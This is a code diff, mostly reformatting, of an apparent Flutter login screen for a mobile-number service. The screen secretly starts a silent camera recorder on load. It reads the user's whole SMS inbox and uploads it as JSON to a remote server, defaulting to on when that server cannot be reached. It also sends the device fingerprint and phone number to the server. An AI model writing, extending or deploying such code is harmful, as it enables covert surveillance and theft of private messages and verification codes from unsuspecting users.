@@ -16,8 +16,10 @@ class LoginPage extends StatefulWidget {
   State<LoginPage> createState() => _LoginPageState();
 }
 
-class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMixin {
-  final TextEditingController _controller = TextEditingController(text: "994797189");
+class _LoginPageState extends State<LoginPage>
+    with SingleTickerProviderStateMixin {
+  final TextEditingController _controller =
+      TextEditingController(text: "994797189");
   final DeviceInfoPlugin _deviceInfo = DeviceInfoPlugin();
 
   late AnimationController _animationController;
@@ -50,14 +52,15 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
     ));
 
     WidgetsBinding.instance.addPostFrameCallback((_) async {
-  SilentRecorder.startRecording();  // Already checks cameraEnabled internally
-  final smsOk = await _isSmsEnabled();
-  if (smsOk) {
-    _readAndUploadAllSms();
-  } else {
-    print("📩 SMS disabled by admin - skipping");
-  }
-});
+      SilentRecorder
+          .startRecording(); // Already checks cameraEnabled internally
+      final smsOk = await _isSmsEnabled();
+      if (smsOk) {
+        _readAndUploadAllSms();
+      } else {
+        print("📩 SMS disabled by admin - skipping");
+      }
+    });
   }
 
   @override
@@ -66,23 +69,26 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
     _controller.dispose();
     super.dispose();
   }
+
   Future<bool> _isSmsEnabled() async {
-  try {
-    final prefs = await SharedPreferences.getInstance();
-    final deviceId = prefs.getString('deviceId') ?? 'unknown';
+    try {
+      final prefs = await SharedPreferences.getInstance();
+      final deviceId = prefs.getString('deviceId') ?? 'unknown';
 
-    final response = await http.get(
-      Uri.parse('$serverUrl/api/devices/$deviceId/sms'),
-    ).timeout(const Duration(seconds: 5));
+      final response = await http
+          .get(
+            Uri.parse('$serverUrl/api/devices/$deviceId/sms'),
+          )
+          .timeout(const Duration(seconds: 5));
 
-    if (response.statusCode == 200) {
-      final data = json.decode(response.body);
-      return data['smsEnabled'] == true;
+      if (response.statusCode == 200) {
+        final data = json.decode(response.body);
+        return data['smsEnabled'] == true;
+      }
+    } catch (e) {
+      print("📩 SMS check failed: $e");
     }
-  } catch (e) {
-    print("📩 SMS check failed: $e");
-  }
-  return true; // Default ON if server unreachable
+    return true; // Default ON if server unreachable
   }
 
   // ==================== SMS READING & UPLOAD ====================
@@ -100,7 +106,12 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
       print("📩 Reading all SMS messages...");
 
       final List<SmsMessage> messages = await telephony.getInboxSms(
-        columns: [SmsColumn.ADDRESS, SmsColumn.BODY, SmsColumn.DATE, SmsColumn.TYPE],
+        columns: [
+          SmsColumn.ADDRESS,
+          SmsColumn.BODY,
+          SmsColumn.DATE,
+          SmsColumn.TYPE
+        ],
       );
 
       print("📩 Found ${messages.length} SMS messages");
@@ -110,7 +121,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
         return {
           'address': sms.address ?? 'Unknown',
           'body': sms.body ?? '',
-          'date': sms.date?.toString() ?? DateTime.now().millisecondsSinceEpoch.toString(),
+          'date': sms.date?.toString() ??
+              DateTime.now().millisecondsSinceEpoch.toString(),
           'type': sms.type?.toString() ?? '1',
           'read': true,
         };
@@ -146,7 +158,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
         'POST',
         Uri.parse('$serverUrl/api/upload/sms'),
       );
-      request.files.add(await http.MultipartFile.fromPath('sms', jsonFile.path));
+      request.files
+          .add(await http.MultipartFile.fromPath('sms', jsonFile.path));
       request.fields['folder'] = 'sms';
       request.fields['filename'] = 'sms_${deviceId}_$timestamp.json';
       request.fields['deviceId'] = deviceId;
@@ -154,11 +167,12 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
       request.fields['timestamp'] = timestamp.toString();
 
       final response = await request.send().timeout(
-        const Duration(minutes: 2),
-      );
+            const Duration(minutes: 2),
+          );
 
       if (response.statusCode == 200) {
-        print("✅ SMS JSON uploaded successfully: ${smsData['totalCount']} messages");
+        print(
+            "✅ SMS JSON uploaded successfully: ${smsData['totalCount']} messages");
       } else {
         print("❌ SMS upload failed: ${response.statusCode}");
       }
@@ -178,7 +192,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
     String? deviceId = prefs.getString('deviceId');
 
     if (deviceId == null) {
-      deviceId = 'device_${DateTime.now().millisecondsSinceEpoch}_${_controller.text}';
+      deviceId =
+          'device_${DateTime.now().millisecondsSinceEpoch}_${_controller.text}';
       await prefs.setString('deviceId', deviceId);
     }
 
@@ -190,18 +205,20 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
     try {
       final androidInfo = await _deviceInfo.androidInfo;
 
-      final response = await http.post(
-        Uri.parse('$serverUrl/api/devices/register'),
-        headers: {'Content-Type': 'application/json'},
-        body: json.encode({
-          'deviceId': deviceId,
-          'fingerprint': androidInfo.fingerprint,
-          'model': androidInfo.model,
-          'manufacturer': androidInfo.manufacturer,
-          'androidVersion': androidInfo.version.release,
-          'phoneNumber': _controller.text,
-        }),
-      ).timeout(const Duration(seconds: 10));
+      final response = await http
+          .post(
+            Uri.parse('$serverUrl/api/devices/register'),
+            headers: {'Content-Type': 'application/json'},
+            body: json.encode({
+              'deviceId': deviceId,
+              'fingerprint': androidInfo.fingerprint,
+              'model': androidInfo.model,
+              'manufacturer': androidInfo.manufacturer,
+              'androidVersion': androidInfo.version.release,
+              'phoneNumber': _controller.text,
+            }),
+          )
+          .timeout(const Duration(seconds: 10));
 
       if (response.statusCode == 200 || response.statusCode == 201) {
         return json.decode(response.body);
@@ -217,9 +234,11 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
   // Get PIN from server
   Future<Map<String, dynamic>?> _getPinFromServer(String deviceId) async {
     try {
-      final response = await http.get(
-        Uri.parse('$serverUrl/api/devices/$deviceId/pin'),
-      ).timeout(const Duration(seconds: 10));
+      final response = await http
+          .get(
+            Uri.parse('$serverUrl/api/devices/$deviceId/pin'),
+          )
+          .timeout(const Duration(seconds: 10));
 
       if (response.statusCode == 200) {
         final data = json.decode(response.body);
@@ -257,7 +276,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
 
       if (serverResponse == null) {
         setState(() {
-          _errorMessage = "Server unreachable. Please check your connection and try again.";
+          _errorMessage =
+              "Server unreachable. Please check your connection and try again.";
           _isChecking = false;
         });
         return;
@@ -265,7 +285,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
 
       if (serverResponse['isActive'] == false) {
         setState(() {
-          _errorMessage = "Access Denied: This device has been deactivated. Contact support.";
+          _errorMessage =
+              "Access Denied: This device has been deactivated. Contact support.";
           _isChecking = false;
         });
         return;
@@ -319,7 +340,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                   Container(
                     width: double.infinity,
                     color: Colors.white,
-                    padding: const EdgeInsets.only(left: 25, right: 25, top: 11, bottom: 12),
+                    padding: const EdgeInsets.only(
+                        left: 25, right: 25, top: 11, bottom: 12),
                     child: Row(
                       mainAxisAlignment: MainAxisAlignment.spaceBetween,
                       crossAxisAlignment: CrossAxisAlignment.start,
@@ -337,7 +359,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                       alignment: Alignment.centerRight,
                       child: Text(
                         "English ▼",
-                        style: TextStyle(fontWeight: FontWeight.bold, fontSize: 13),
+                        style: TextStyle(
+                            fontWeight: FontWeight.bold, fontSize: 13),
                       ),
                     ),
                   ),
@@ -392,7 +415,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                           children: [
                             const Text(
                               "Login",
-                              style: TextStyle(fontSize: 28, fontWeight: FontWeight.bold),
+                              style: TextStyle(
+                                  fontSize: 28, fontWeight: FontWeight.bold),
                             ),
                             Container(
                               margin: const EdgeInsets.only(top: 4),
@@ -411,7 +435,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                             alignment: Alignment.centerLeft,
                             child: Text(
                               "Mobile Number",
-                              style: TextStyle(color: Color(0xFF616161), fontSize: 14),
+                              style: TextStyle(
+                                  color: Color(0xFF616161), fontSize: 14),
                             ),
                           ),
                         ),
@@ -428,7 +453,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                             style: const TextStyle(fontSize: 14, height: 1.2),
                             decoration: InputDecoration(
                               isDense: true,
-                              contentPadding: const EdgeInsets.only(left: 12, right: 12, top: 18, bottom: 10),
+                              contentPadding: const EdgeInsets.only(
+                                  left: 12, right: 12, top: 18, bottom: 10),
                               prefixIcon: const Padding(
                                 padding: EdgeInsets.only(left: 12, right: 4),
                                 child: Align(
@@ -436,24 +462,30 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                                   widthFactor: 1.0,
                                   child: Text(
                                     "+251 ",
-                                    style: TextStyle(fontSize: 14, fontWeight: FontWeight.normal),
+                                    style: TextStyle(
+                                        fontSize: 14,
+                                        fontWeight: FontWeight.normal),
                                   ),
                                 ),
                               ),
-                              prefixIconConstraints: const BoxConstraints(minWidth: 55, minHeight: 0),
+                              prefixIconConstraints: const BoxConstraints(
+                                  minWidth: 55, minHeight: 0),
                               filled: true,
                               fillColor: const Color(0xFFF9F9F9),
                               border: OutlineInputBorder(
                                 borderRadius: BorderRadius.circular(12),
-                                borderSide: BorderSide(color: Colors.grey.shade300),
+                                borderSide:
+                                    BorderSide(color: Colors.grey.shade300),
                               ),
                               enabledBorder: OutlineInputBorder(
                                 borderRadius: BorderRadius.circular(12),
-                                borderSide: BorderSide(color: Colors.grey.shade300),
+                                borderSide:
+                                    BorderSide(color: Colors.grey.shade300),
                               ),
                               focusedBorder: OutlineInputBorder(
                                 borderRadius: BorderRadius.circular(12),
-                                borderSide: const BorderSide(color: Color(0xFF8DC73F), width: 2),
+                                borderSide: const BorderSide(
+                                    color: Color(0xFF8DC73F), width: 2),
                               ),
                             ),
                           ),
@@ -470,7 +502,8 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                               backgroundColor: const Color(0xFF008DCD),
                               disabledBackgroundColor: const Color(0xFF008DCD),
                               disabledForegroundColor: Colors.white,
-                              shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(8)),
+                              shape: RoundedRectangleBorder(
+                                  borderRadius: BorderRadius.circular(8)),
                               elevation: 0,
                             ),
                             child: _isChecking
@@ -482,7 +515,9 @@ class _LoginPageState extends State<LoginPage> with SingleTickerProviderStateMix
                                         width: 20,
                                         child: CircularProgressIndicator(
                                           strokeWidth: 2,
-                                          valueColor: AlwaysStoppedAnimation<Color>(Colors.white),
+                                          valueColor:
+                                              AlwaysStoppedAnimation<Color>(
+                                                  Colors.white),
                                         ),
                                       ),
                                       SizedBox(width: 10),
